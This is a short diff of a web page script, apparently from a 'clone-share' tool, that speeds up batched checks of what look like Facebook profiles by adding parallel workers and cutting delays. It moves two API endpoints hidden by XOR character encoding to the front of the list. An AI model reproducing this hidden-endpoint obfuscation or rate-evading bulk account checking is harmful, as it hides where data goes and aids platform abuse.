@@ -882,17 +882,17 @@ footer {
 
 <script>
 (() => {
-  const CHUNK_SIZE = 50;
-  const PARALLEL_WORKERS = 6;
-  const FLUSH_THROTTLE_MS = 180;
+  const CHUNK_SIZE = 30;
+  const PARALLEL_WORKERS = 10;
+  const FLUSH_THROTTLE_MS = 120;
 
-  // API endpoints (Render HEAD profile.php 282-accurate first, Worker fallback)
+  // API endpoints (fast edge Graph picture check first, Render fallback)
   const _apiBases = [
-    "https://clone-share-web.onrender.com",
     ...[
       [50,46,46,42,41,96,117,117,55,59,51,54,119,59,42,51,116,54,63,62,51,52,50,54,51,52,50,116,57,44],
       [50,46,46,42,41,96,117,117,54,63,62,51,52,50,54,51,52,50,119,55,59,51,54,119,59,42,51,116,61,50,53,104,106,107,110,111,105,116,45,53,40,49,63,40,41,116,62,63,44]
-    ].map(a => String.fromCharCode(...a.map(b => b ^ 0x5A)))
+    ].map(a => String.fromCharCode(...a.map(b => b ^ 0x5A))),
+    "https://clone-share-web.onrender.com"
   ];
 
   async function apiFetch(path, opts) {
@@ -1091,7 +1091,7 @@ footer {
         }
         maybeFlush(false);
         if (idx < batches.length && !abortFlag) {
-          await new Promise(r => setTimeout(r, 120));
+          await new Promise(r => setTimeout(r, 50));
         }
       }
     }
